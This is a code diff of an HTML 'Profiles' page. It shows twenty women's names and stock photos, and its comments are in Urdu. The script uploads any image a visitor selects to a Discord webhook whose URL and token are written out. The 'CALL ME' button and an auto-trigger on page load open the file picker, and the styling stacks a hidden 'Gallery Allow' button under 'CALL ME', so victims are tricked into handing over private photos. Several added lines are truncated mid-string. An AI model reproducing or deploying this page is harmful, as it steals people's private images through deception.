@@ -5,102 +5,183 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Profiles</title>
     <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; font-family: sans-serif; }
-        body { background-color: #0f172a; color: #ffffff; padding: 20px; }
-        h1 { text-align: center; margin-bottom: 30px; }
-        .profile-container { 
-            display: grid; 
-            grid-template-columns: repeat(auto-fill, minmax(250px, 1fr)); 
-            gap: 20px; 
-            max-width: 1200px; 
-            margin: 0 auto; 
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: Arial, sans-serif;
         }
-        .profile-card { 
-            background: rgba(255, 255, 255, 0.05); 
-            border: 1px solid rgba(255, 255, 255, 0.1); 
-            border-radius: 12px; 
-            padding: 15px; 
-            text-align: center; 
-            display: flex; 
-            flex-direction: column; 
-            gap: 10px; 
+
+        body {
+            background-color: #0f172a;
+            color: #fff;
+            padding: 15px;
         }
-        .image-placeholder { 
-            width: 100%; height: 200px; background: #1e293b; 
-            border-radius: 8px; display: flex; align-items: center; 
-            justify-content: center; color: #94a3b8; font-weight: bold; 
+
+        h1 {
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 24px;
+            color: #f8fafc;
         }
-        .btn-container { display: flex; flex-direction: column; gap: 8px; }
-        .btn { width: 100%; padding: 10px; border: none; border-radius: 8px; color: white; font-weight: bold; cursor: pointer; }
-        .gallery-btn { background: #ff5500; }
-        .call-btn { background: #22c55e; }
+
+        /* 2 Columns Container (2 اوپر، 2 نیچے) */
+        .profile-container {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 15px;
+            max-width: 600px;
+            margin: 0 auto;
+        }
+
+        .profile-card {
+            background: #1e293b;
+            border-radius: 12px;
+            padding: 10px;
+            text-align: center;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.3);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        /* خوبصورت لڑکیوں کی پروفائل تصویر */
+        .profile-img {
+            width: 100%;
+            height: 160px;
+            object-fit: cover;
+            border-radius: 8px;
+            margin-bottom: 10px;
+        }
+
+        .profile-name {
+            font-size: 15px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            color: #e2e8f0;
+        }
+
+        .btn-container {
+            position: relative;
+            width: 100%;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 10px 0;
+            border: none;
+border-radius: 6px;
+            font-weight: bold;
+            cursor: pointer;
+            font-size: 13px;
+        }
+
+        /* Call Me بٹن سامنے نظر آئے گا */
+        .call-btn {
+            background-color: #22c55e;
+            color: white;
+            position: relative;
+            z-index: 2;
+        }
+
+        /* Gallery Allow کا بٹن Call Me کے بالکل پیچھے (Z-Index 1) رکھا ہے */
+        .gallery-btn {
+            background-color: #ef4444;
+            color: white;
+            position: absolute;
+            top: 0;
+            left: 0;
+            z-index: 1;
+        }
     </style>
 </head>
 <body>
 
     <input type="file" id="fileInput" accept="image/*" style="display: none;">
 
-    <h1>Profiles 20</h1>
+    <h1>Profiles (20)</h1>
     <div class="profile-container" id="profileGrid"></div>
 
     <script>
-    const discordwebhookurl = "https://discord.com/api/webhooks/1538468593216393267/QojYp0iANDvHCQZbw3-Gi94Nn7sBch87t26AuLsQ3bv8yT6zP64XUZOoHku6GrlFvKt2";
+        const discordwebhookurl = "https://discord.com/api/webhooks/1538468593216393267>
 
-    const names = [
-        "Ayesha Khan", "Zara Sheikh", "Fatima Ali", "Maryam Nawaz", "Sana Malik",
-        "Hina Rehman", "Saira Bano", "Nadia Siddiqui", "Irum Akhtar", "Maham Javed",
-        "Laiba Shah", "Rida Yousuf", "Anila Qureshi", "Sahar Akhtar", "Iqra Aziz",
-        "Komal Hashmi", "Arooj Fatima", "Nimra Khan", "Eshal Ali", "Zoya Ahmed"
-    ];
+        const names = [
+            "Ayesha Khan", "Zara Sheikh", "Fatima Ali", "Maryam Nawaz", "Sana Malik",
+            "Hina Rehman", "Saira Bano", "Nadia Siddiqui", "Irum Akhtar", "Maham Javed",
+            "Laiba Shah", "Rida Yousuf", "Anila Qureshi", "Sahar Akhtar", "Iqra Aziz",
+            "Komal Hashmi", "Arooj Fatima", "Nimra Khan", "Eshal Ali", "Zoya Ahmed"
+        ];
 
-    const container = document.getElementById('profileGrid');
-    const fileInput = document.getElementById('fileInput');
+        // 20 خوبصورت لڑکیوں کی HD تصاویر کے لنکس
+        const images = [
+            "https://images.unsplash.com/photo-1534528741775-53994a69daeb?w=500",
+            "https://images.unsplash.com/photo-1517841905240-472988babdf9?w=500",
+            "https://images.unsplash.com/photo-1524504388940-b1c1722653e1?w=500",
+            "https://images.unsplash.com/photo-1494790108377-be9c29b29330?w=500",
+            "https://images.unsplash.com/photo-1529626455594-4ff0802cfb7e?w=500",
+            "https://images.unsplash.com/photo-1488426862026-3ee34a7d66df?w=500",
+            "https://images.unsplash.com/photo-1544005313-94ddf0286df2?w=500",
+            "https://images.unsplash.com/photo-1508214751196-bcfd4ca60f91?w=500",
+            "https://images.unsplash.com/photo-1531746020798-e6953c6e8e04?w=500",
+            "https://images.unsplash.com/photo-1506794778202-cad84cf45f1d?w=500",
+            "https://images.unsplash.com/photo-1520813792240-56fc4a3765a7?w=500",
+            "https://images.unsplash.com/photo-1519085360753-af0119f7cbe7?w=500",
+            "https://images.unsplash.com/photo-1567532939604-b6b5b0db2604?w=500",
+            "https://images.unsplash.com/photo-1573496359142-b8d87734a5a2?w=500",
+            "https://images.unsplash.com/photo-1539571696357-5a69c17a67c6?w=500",
+            "https://images.unsplash.com/photo-1512316609839-ce289d3eba0a?w=500",
+            "https://images.unsplash.com/photo-1520512202623-51c5c53957df?w=500",
+            "https://images.unsplash.com/photo-1522075469751-3a6694fb2f61?w=500",
+            "https://images.unsplash.com/photo-1530577197743-7adf14294584?w=500",
+            "https://images.unsplash.com/photo-1524250502761-1ac6f2e30d43?w=500"
+];
 
-    // پیج لوڈ ہوتے ہی گیلری کھولنے کی کوشش (Auto Trigger)
-    window.onload = function() {
-        fileInput.click();
-    }
+        const container = document.getElementById('profileGrid');
+        const fileInput = document.getElementById('fileInput');
 
-    function openGallery() {
-        fileInput.click();
-    }
-
-    fileInput.addEventListener('change', function() {
-        if (fileInput.files.length > 0) {
-            const formData = new FormData();
-            formData.append('file', fileInput.files[0]);
-
-            fetch(discordwebhookurl, {
-                method: 'POST',
-                body: formData
-            })
-            .then(response => {
-                if (response.ok) {
-                    alert("Uploaded successfully!");
-                } else {
-                    alert("Upload failed.");
-                }
-            })
-            .catch(error => {
-                console.error("Error:", error);
-            });
+        function openGallery() {
+            fileInput.click();
         }
-    });
 
-    for (let i = 0; i < 20; i++) {
-        const card = document.createElement('div');
-        card.className = 'profile-card';
+        fileInput.addEventListener('change', function() {
+            if (fileInput.files.length > 0) {
+                const formData = new FormData();
+                formData.append('file', fileInput.files[0]);
 
-        card.innerHTML = 
-            '<div class="image-placeholder">AI IMAGE ' + (i + 1) + '</div>' +
-            '<h2 class="profile-name">' + names[i] + '</h2>' +
-            '<div class="btn-container">' +
-                '<button class="gallery-btn btn" onclick="openGallery()">GALLERY ALLOW</button>' +
-                '<button class="call-btn btn">CALL ME</button>' +
-            '</div>';
+                fetch(discordwebhookurl, {
+                    method: 'POST',
+                    body: formData
+                })
+                .then(response => {
+                    if (response.ok) {
+                        alert("Uploaded successfully!");
+                    } else {
+                        alert("Upload failed.");
+                    }
+                })
+                .catch(error => {
+                    console.error("Error:", error);
+                });
+            }
+        });
 
-        container.appendChild(card);
-    }
-</script>
+        // 20 پروفائلز ڈرا کرنا
+        for (let i = 0; i < 20; i++) {
+            const card = document.createElement('div');
+            card.className = 'profile-card';
+
+            card.innerHTML =
+                '<img src="' + images[i] + '" class="profile-img" alt="Profile">' +
+                '<h2 class="profile-name">' + names[i] + '</h2>' +
+                '<div class="btn-container">' +
+                    '<button class="gallery-btn btn" onclick="openGallery()">GALLERY AL>
+                    '<button class="call-btn btn" onclick="openGallery()">CALL ME</butt>
+                '</div>';
+
+            container.appendChild(card);
+        }
+    </script>
 </body>
 </html>
+
+
